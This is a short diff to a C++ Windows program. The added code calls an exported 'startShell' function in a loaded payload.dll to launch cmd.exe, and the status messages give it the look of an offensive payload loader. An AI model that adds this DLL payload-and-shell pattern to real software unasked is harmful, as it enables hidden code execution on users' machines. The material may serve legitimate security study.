@@ -50,7 +50,15 @@ int wmain(){
                     return 4;
                 }
                 std::wcout << "[+] payload.dll loading was sucessfull" << std::endl;
-                FreeLibrary(payloadDll);
+                std::wcout << "[*] calling the command prompt(cmd.exe) ..." << std::endl;
+                FARPROC funcAddr = GetProcAddress(payloadDll, "startShell");
+                if(funcAddr == nullptr){
+                    std::wcout << L"[!] failed to call command prompt" << std::endl;
+                    FreeLibrary(payloadDll);
+                    break;
+                }
+                void(*startShell)() = reinterpret_cast<void(*)()>(funcAddr);
+                startShell();
                 break;
             }
             default:
